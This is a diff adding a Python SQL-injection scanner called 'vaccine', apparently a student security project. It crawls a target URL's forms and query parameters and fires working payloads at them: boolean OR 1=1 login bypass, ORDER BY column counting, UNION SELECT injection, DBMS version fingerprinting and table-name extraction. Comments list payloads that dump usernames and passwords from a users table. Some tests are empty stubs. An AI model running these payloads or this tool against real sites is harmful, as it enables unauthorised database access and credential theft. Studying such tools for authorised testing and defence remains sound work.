@@ -1,0 +1,551 @@
+#!/usr/bin/env python3
+
+import sys
+import argparse
+import logging
+import json
+import re
+from pathlib import Path
+from typing import TypedDict
+from urllib.parse import urlparse, urljoin, parse_qsl
+
+import requests
+from bs4 import BeautifulSoup
+
+DEFAULT_ARCHIVE = "./data/"
+DEFAULT_REPORT = "vulnerability_report.json"
+DEFAULT_REQUEST = "GET"
+TIMEOUT = 5
+MARKER = "VACCINE42"
+SQL_MARKER = f"'{MARKER}'"
+
+log = logging.getLogger("VACCINE")
+
+class VaccineError(Exception):
+    """Base class for all errors"""
+
+class ColorFormatter(logging.Formatter):
+    """Base class for log color formatting"""
+    COLORS = {
+        logging.DEBUG: "\033[90m", # grey
+        logging.INFO: "\033[32m", # green
+        logging.WARNING: "\033[33m", # yellow
+        logging.ERROR: "\033[31m", # red
+        logging.CRITICAL: "\033[1;31m", # bold_red
+    }
+
+    def format(self, record):
+        text = super().format(record)
+        color = self.COLORS.get(record.levelno, "")
+        return f"{color}{text}\033[0m"
+
+def configure_logging(level=logging.INFO):
+    log.setLevel(level)
+    log.propagate=False
+    if log.handlers:
+        return
+    handler = logging.StreamHandler()
+    handler.setFormatter(
+        ColorFormatter("[%(asctime)s]  [ %(levelname)-8s ]  %(message)s", datefmt="%H:%M:%S"))
+    log.addHandler(handler)
+
+# ' UNION SELECT NULL,NULL--
+# ' UNION SELECT NULL,'a'-- : 200 when NULL number matches
+# ' UNION SELECT username,password FROM users-- : double column
+# ' UNION SELECT NULL,username||'~'||password FROM users-- : single column
+# ' ORDER BY 2 : error at ORDER BY 3
+# MYSQL specific: ' UNION SELECT NULL,NULL--+ (+ here for space) or ' UNION SELECT NULL,NULL#
+# MYSQL specific to retrieve version: ' UNION SELECT @@version,NULL#
+
+# Enumeration: ' UNION SELECT table_name,NULL FROM information_schema.tables--
+# ' UNION SELECT column_name,NULL FROM information_schema.columns WHERE table_name='users'--
+# ' UNION SELECT username,password FROM users WHERE username_wondnj='administrator'--
+
+# - Microsoft, MySQL: `SELECT @@version`
+# - Oracle: `SELECT * FROM v$version`
+# - PostgreSQL: `SELECT version()`
+class Finding(TypedDict):
+    "sqli injection result? - TODO"
+    method: str
+    url: str
+    severity: str # "LOW" | "MEDIUM" | "HIGH" | "CRITICAL"
+    field: str
+    technique: str
+    payload: str
+
+class Target(TypedDict):
+    url: str
+    method: str
+    params: dict[str, str]
+
+class SQLInjectionScanner():
+    def __init__(
+        self,
+        url: str,
+        archive:str = DEFAULT_ARCHIVE,
+        method:str = DEFAULT_REQUEST,
+    ) -> None:
+        self.url = url
+        self.archive = archive
+        self.method = method
+        self.session = requests.Session()
+    
+    # TESTS = [
+    #     {"name": "boolean-and",
+    #      "type": "boolean",
+    #      "payload": "' AND 1=1-- ",
+    #      "false_payload": "' AND 1=0-- "
+    #      },
+    #      {"name": "boolean-or",
+    #       "type": "boolean",
+    #       "payload": "' OR 1=1-- ",
+    #       "false_payload": "' OR 1=0-- "
+    #      },
+    #      {"name": "boolean-or-not",
+    #       "type": "boolean",
+    #       "payload": "' OR NOT 1=1-- ",
+    #       "false_payload": "' OR NOT 1=0-- "
+    #      },
+    # ]
+    SKIP_TYPES = {"button", "link", "image", "submit", "reset", "file"}
+
+    @staticmethod
+    def send_request(session, target, params, allow_redirects=False) -> requests.Response | None:
+        """returns HTTP response or None"""
+        log.debug("params=%r", params)
+        try:
+            if target["method"] == DEFAULT_REQUEST:
+                return session.get(target["url"], params, timeout=TIMEOUT, allow_redirects=allow_redirects)
+            return session.post(target["url"], data=params, timeout=TIMEOUT, allow_redirects=allow_redirects)
+        except requests.RequestException as e:
+            log.error("request failed: %s", e)
+            return None
+
+    @staticmethod
+    def get_signature(response) -> tuple[int, str | None, int]:
+        """Get status code, url and response text length
+        NOTE:
+        As login success often uses redirect and `allow_redirects=False` is used in request,
+        `status_code` and `length` would be identical.
+        `response.headers.get("location")` is required to compare the difference.
+        true payload location = "/members.asp" while false_payload location = "/login.asp?error=1
+        """
+        return (response.status_code, response.headers.get("location"), len(response.text))
+
+    @staticmethod
+    def same_signature(a, b):
+        if a[0] != b[0] or a[1] != b[1]:
+            return False
+        delta = abs(a[2] - b[2])
+        return delta / max(a[2], b[2], 1) <= 0.05
+
+    def target_generator(self):
+        """
+        Gathers all targets (query and field parameters) that can be used to test SQLi
+        """
+        # split url into scheme, netloc, path, query and fragment
+        parsed = urlparse(self.url)
+        # clear query and fragment
+        base_url = parsed._replace(query="", fragment="").geturl()
+        # turn query into dict: ?id=0&sort=asc -> {"id":"0", "sort":"asc"}
+        query_params = dict(parse_qsl(parsed.query))
+        if query_params:
+            yield {"url": base_url, "method": DEFAULT_REQUEST, "params": query_params}
+
+        response = self.send_request(self.session, {"url": self.url, "method":DEFAULT_REQUEST}, None, True)
+        if response is None:
+            return
+        body = response.text
+        page_url = response.url
+        soup = BeautifulSoup(body, features="html.parser")
+    
+        for form in soup.find_all("form"):
+            action = urljoin(page_url, form.get("action") or page_url)
+            # urljoin("http://target.com/folder/page.asp", "login.asp") -> "http://target.com/login.asp"
+            # urljoin("http://target.com/login.asp", "http://target.com/login.asp") -> "http://target.com/login.asp"
+            method = (form.get("method") or DEFAULT_REQUEST).upper()
+            params = {}
+            # should i check if form exists here?
+            for field in form.find_all(["input", "textarea", "select"]):
+                name = field.get("name")
+                if not name:
+                    continue
+                if field.name == "input" and field.get("type", "").lower() in self.SKIP_TYPES:
+                    continue
+                if field.name == "textarea":
+                    value = field.get_text()
+                elif field.name == "select":
+                    option = field.find("option", selected=True) or field.find("option")
+                    value = option.get("value", option.get_text()) if option else ""
+                else:
+                    value = field.get("value", "")
+                params[name] = value
+            if params:
+                yield {"url": action, "method": method, "params": params}
+
+    def boolean_test(self, field, base, target) -> Finding | None:
+        "Boolean true/false tests"
+
+        def build_boolean_payloads(field, value, params):
+            """
+            Create boolean payload pair
+            NOTE:
+            Numeric fields need numeric-style conditions.
+            String fields need quote/comment handling.
+            Login fields need separate logic.
+            """
+            if str(value).isdigit():
+                if str(value) == "0":
+                    return "0 OR 1=1", "0 OR 1=0"
+                return f"{value} AND 1=1", f"{value} AND 1=0"
+            # if this form has a password field and we are currently testing a non-password field
+            if any("pass" in key.lower() for key in params) and "pass" not in field.lower():
+                return "no_such_user' OR 1=1-- ", "no_such_user' OR 1=0-- "
+            return "' OR 1=1-- ", "' OR 1=0-- "
+
+        def classify_finding(field, params, true_payload, true_sig, false_sig):
+            """Basic boolean SQLi risk level classifier"""
+            login_form = any("pass" in key.lower() for key in params)
+            true_status, true_location, true_len = true_sig
+            f_status, f_location, f_len = false_sig
+            if login_form and "OR 1=1" in true_payload and "pass" not in field.lower():
+                return "CRITICAL", "authentication bypass"
+            if true_status == 500 or f_status == 500:
+                return "MEDIUM", "conditional error"
+            if true_status != f_status:
+                return "HIGH", "boolean response difference"
+            if true_location != f_location:
+                return "HIGH", "redirect difference"
+            delta = abs(true_len - f_len)
+            max_len = max(true_len, f_len, 1)
+            if delta / max_len >= 0.05: # 5% difference in content length
+                return "MEDIUM", "body length difference"
+            return "LOW", "response difference"
+
+        # payload_pair(key, value, dict)
+        true_payload, false_payload = build_boolean_payloads(
+            field, base[field], base
+        )
+        true_params = dict(base)
+        false_params = dict(base)
+        true_params[field] = true_payload
+        false_params[field] = false_payload
+        # use separate session so a true payload doesn't contaminate the false payload
+        true_res = self.send_request(requests.Session(), target, true_params)
+        false_res = self.send_request(requests.Session(), target, false_params)
+        if true_res is None or false_res is None:
+            return None
+        true_sig = self.get_signature(true_res)
+        false_sig = self.get_signature(false_res)
+        if true_sig != false_sig:
+            severity, technique = classify_finding(field, base, true_payload, true_sig, false_sig)
+            return {
+                "method":target["method"],
+                "url":target["url"],
+                "severity":severity,
+                "field":field,
+                "technique": technique,
+                "payload": true_payload
+            }
+        return None
+
+    @staticmethod
+    def error_test():
+        "Error ased test + DB fingerprinting"
+
+    @staticmethod
+    def time_test():
+        "Time based tests"
+
+    def union_test(self, field, base, target) -> list[Finding] | None:
+        """
+        Order by test followed by union test: column count + DB extraction
+        """
+        VERSION_PATTERNS = {
+            "mysql": r"^\d+\.\d+",
+            "mssql": r"Microsoft SQL Server",
+            "postgresql": r"PostgreSQL",
+            "oracle": r"Oracle Database"
+        }
+
+        def build_order_by_payload(value, n):
+            "Create `ORDER BY` payload"
+            if str(value).isdigit():
+                return f"{value} ORDER BY {n}-- "
+            return f"{value}' ORDER BY {n}-- "
+
+        def build_union_payload(value, n):
+            "Create `UNION SELECT` payload"
+            null_str = ",".join(["NULL"] * n)
+            if str(value).isdigit():
+                return f"{value} UNION SELECT {null_str}-- "
+            return f"{value}' UNION SELECT {null_str}-- "
+
+        def build_union_payloads(value, n):
+            """Create `UNION SELECT` payload
+            Build: <SQL_MARKER>,NULL,NULL-- , NULL,<SQL_MARKER>,NULL-- , NULL,NULL,<SQL_MARKER>--
+            """
+            for idx in range(n):
+                columns = ["NULL"] * n
+                columns[idx] = SQL_MARKER
+                prefix = str(value) if str(value).isdigit() else f"{str(value)}'"
+                yield f"{prefix} UNION SELECT {','.join(columns)}-- ", idx
+
+        def build_string_payload(value, indexes, n):
+            columns = ["NULL"] * n
+            for idx in indexes:
+                columns[idx] = SQL_MARKER
+            prefix = str(value) if str(value).isdigit() else f"{str(value)}'"
+            return f"{prefix} UNION SELECT {','.join(columns)}-- "
+
+        def order_by_column_count(field, base, target) -> int:
+            base_res = self.send_request(requests.Session(), target, dict(base))
+            if base_res is None:
+                return 0
+            baseline_sig = self.get_signature(base_res)
+            last_n = 0
+            for n in range(1, 21):
+                params = dict(base)
+                params[field] = build_order_by_payload(base[field], n)
+                res = self.send_request(requests.Session(), target, params)
+                if res is None:
+                    continue
+                sig = self.get_signature(res)
+                if self.same_signature(baseline_sig, sig):
+                    last_n = n
+                    continue
+                return last_n
+            return last_n
+
+        def find_string_columns(field, base, target, n):
+            str_columns = []
+            str_payloads = []
+            for payload, idx in build_union_payloads(base[field], n):
+                params = dict(base)
+                params[field] = payload
+                check = self.send_request(requests.Session(), target, params)
+                if check is None:
+                    continue
+                if check.status_code < 500 and MARKER in check.text:
+                    str_columns.append(idx)
+                    str_payloads.append(payload)
+            return str_columns, str_payloads
+
+        def fingerprint_db(field, base, target, payload):
+            """Retrieve version of DBMS"""
+            payloads = {
+                "mysql": payload.replace(SQL_MARKER, f"CONCAT('{MARKER}',@@version)", 1),
+                "mssql": payload.replace(SQL_MARKER, f"'{MARKER}'+@@version", 1),
+                "postgresql": payload.replace(SQL_MARKER, f"'{MARKER}'||version()", 1),
+                "oracle": payload.replace(SQL_MARKER, f"'{MARKER}'|| (SELECT banner FROM v$version WHERE ROWNUM=1)", 1)
+            }
+            results = {}
+            for dbms, db_payload in payloads.items():
+                params = dict(base)
+                params[field] = db_payload
+                res = self.send_request(requests.Session(), target, params)
+                if res is None:
+                    continue
+                if res.status_code < 500 and MARKER in res.text:
+                    # get the version (the last one in page as first can be heading/payload itself)
+                    tail = res.text.rsplit(MARKER, 1)[1]
+                    version = tail.split("<", 1)[0].strip() # assuming version is followed by HTML tag
+                    if not re.search(VERSION_PATTERNS[dbms], version, re.IGNORECASE):
+                        continue
+                    results[dbms] = {
+                        "status": res.status_code,
+                        "length": len(res.text),
+                        "payload": db_payload,
+                        "version": version
+                    }
+            return results
+
+        def fingerprint_schema(field, base, target, payload, db_candidates):
+            expressions = {
+                        "mysql": f"CONCAT('{MARKER}',table_name)",
+                        "mssql": f"'{MARKER}'+table_name",
+                        "postgresql": f"'{MARKER}'||table_name",
+                        "oracle": f"'{MARKER}'||table_name",
+                    }
+            sources = {
+                        "mysql": "information_schema.tables LIMIT 1",
+                        "mssql": "information_schema.tables",
+                        "postgresql": "information_schema.tables LIMIT 1",
+                        "oracle": "all_tables WHERE ROWNUM=1"
+                    }
+            results = {}
+            for dbms, info in db_candidates.items():
+                exp = expressions[dbms]
+                db_payload = payload.replace(SQL_MARKER, exp, 1)
+                db_payload = db_payload.replace("-- ", f" FROM {sources[dbms]}-- ", 1)
+                params = dict(base)
+                params[field] = db_payload
+                res = self.send_request(requests.Session(), target, params)
+                if res is None:
+                    continue
+                if res.status_code < 500 and MARKER in res.text:
+                    # get the tables (the last one in page as first can be heading/payload itself)
+                    tail = res.text.rsplit(MARKER, 1)[1]
+                    tables = tail.split("<", 1)[0].strip() # assuming version is followed by HTML tag
+                    if not re.fullmatch(r"[A-Za-z0-9_$#]+", tables):
+                        continue
+                    results[dbms] = {
+                        "status": res.status_code,
+                        "length": len(res.text),
+                        "payload": db_payload,
+                        "tables": tables
+                    }
+            return results
+
+        findings = []
+        # test if ORDER BY works
+        n = order_by_column_count(field, base, target)
+        if not n:
+            return None
+        finding = {"method":target["method"],
+            "url":target["url"],
+            "severity":"HIGH",
+            "field":field,
+            "technique": "ORDER BY sqli",
+            "payload": build_order_by_payload(base[field], n)}
+        self.record_finding(findings, finding)
+        # test if UNION SELECT works
+        params = dict(base)
+        params[field] = build_union_payload(base[field], n)
+        union_res = self.send_request(requests.Session(), target, params)
+        if union_res is None:
+            return findings
+        if union_res.status_code >= 500:
+            return findings
+        finding = {"method":target["method"],
+            "url":target["url"],
+            "severity":"HIGH",
+            "field":field,
+            "technique": "UNION SELECT sqli",
+            "payload": params[field]}
+        self.record_finding(findings, finding)
+        # Identifying String-Compatible Columns
+        str_columns, str_payloads = find_string_columns(field, base, target, n)
+        if not str_columns:
+            return findings
+        column_text = ", ".join(str(idx + 1) for idx in str_columns)
+        finding = {"method":target["method"],
+        "url":target["url"],
+        "severity":"HIGH",
+        "field":field,
+        "technique": (f"string-compatible columns:{len(str_columns)}/{n} ({column_text})"),
+        "payload": " | ".join(str_payloads)}
+        self.record_finding(findings, finding)
+        # Combined String-Compatible Column test
+        combined_payload = build_string_payload(base[field], str_columns, n)
+        params = dict(base)
+        params[field] = combined_payload
+        combined_res = self.send_request(requests.Session(), target, params)
+        if combined_res is not None and combined_res.status_code < 500 and combined_res.text.count(MARKER) >= len(str_columns):
+            finding = {"method":target["method"],
+                "url":target["url"],
+                "severity":"HIGH",
+                "field":field,
+                "technique": "combined string-compatible UNION payload confirmed",
+                "payload": combined_payload}
+            self.record_finding(findings, finding)
+        # Fingerprint DBMS
+        db_candidates = fingerprint_db(field, base, target, str_payloads[0])
+        if not db_candidates:
+            return findings
+        for dbms, info in db_candidates.items():
+            finding = {"method":target["method"],
+                "url":target["url"],
+                "severity":"HIGH",
+                "field":field,
+                "technique": f"DBMS candidate: {dbms} | version: {info['version']}",
+                "payload": info["payload"]}
+            self.record_finding(findings, finding)
+        schema = fingerprint_schema(field, base, target, str_payloads[0], db_candidates)
+        if schema:
+            for dbms, info in schema.items():
+                finding = {"method":target["method"],
+                    "url":target["url"],
+                    "severity":"HIGH",
+                    "field":field,
+                    "technique": f"DBMS candidate: {dbms} | tables: {info['tables']}",
+                    "payload": info["payload"]}
+                self.record_finding(findings, finding)
+        return findings
+
+    def scan(self) -> list[Finding]:
+        "Scan for possible SQLi and return results"
+    
+        def normalize_params(params, placeholder="x"):
+            "replace empty params with placeholder `x`"
+            return {k:(v if v not in ("", None) else placeholder) for k,v in params.items()}
+
+        findings: list[Finding] = []
+        for target in self.target_generator():
+            for field in target["params"]:
+                # replace empty values with placeholder `x`
+                base = normalize_params(target["params"])
+                boolean_result = self.boolean_test(field, base, target)
+                if boolean_result:
+                    self.record_finding(findings, boolean_result)
+                    union_results = self.union_test(field, base, target)
+                    findings.extend(union_results or [])
+        return findings
+
+    @staticmethod
+    def record_finding(findings: list[Finding], finding:Finding):
+        """
+        Append finding to the list of findings and
+        Log the finding
+        """
+        findings.append(finding)
+        log.info("%s %s | severity=%s | field=%s | technique=%s | payload=%s",
+            finding["method"], finding["url"], finding["severity"],
+            finding["field"], finding["technique"], finding["payload"]
+        )
+
+    def generate_report(self, findings:list[Finding]):
+        """Write findings to an output file"""
+        path = Path(self.archive)
+        file = path
+        try:
+            if path.is_dir() or str(self.archive).endswith(("/", "\\")):
+                file = path / DEFAULT_REPORT
+            file.parent.mkdir(parents=True, exist_ok=True)
+            file.write_text(json.dumps(findings, indent=2), encoding="utf-8")
+        except OSError as e:
+            log.error("cannot write report %s: %s", file, e)
+            return
+        log.info("report generated: %s", file)
+
+def parse_args(argv=None) -> argparse.Namespace:
+    """
+    ./vaccine [-oX] URL
+        -o : Archive file, if not specified it will be stored in a default one.
+        -X : Type of request, if not specified GET will be used.
+    """
+    parser = argparse.ArgumentParser(prog="vaccine")
+    parser.add_argument("url", metavar="URL", help="target URL")
+    parser.add_argument("-o", default=DEFAULT_ARCHIVE, metavar="FILE", help=f"archive file (default {DEFAULT_ARCHIVE})")
+    parser.add_argument("-X", default=DEFAULT_REQUEST, metavar="REQUEST", help=f"type of request (default {DEFAULT_REQUEST})")
+    return parser.parse_args(argv)
+
+def main(argv=None) -> int:
+    configure_logging(logging.DEBUG)
+    args = parse_args(argv)
+
+    # Create scanner instance
+    try:
+        scanner = SQLInjectionScanner(args.url, args.o, args.X)
+        # Run scan
+        findings:list[Finding] = scanner.scan()
+
+        # Generate report
+        # scanner.generate_report(findings)
+    except KeyboardInterrupt:
+        log.warning("interrupted by user")
+        return 130
+    return 0
+
+if __name__ == "__main__":
+    sys.exit(main())
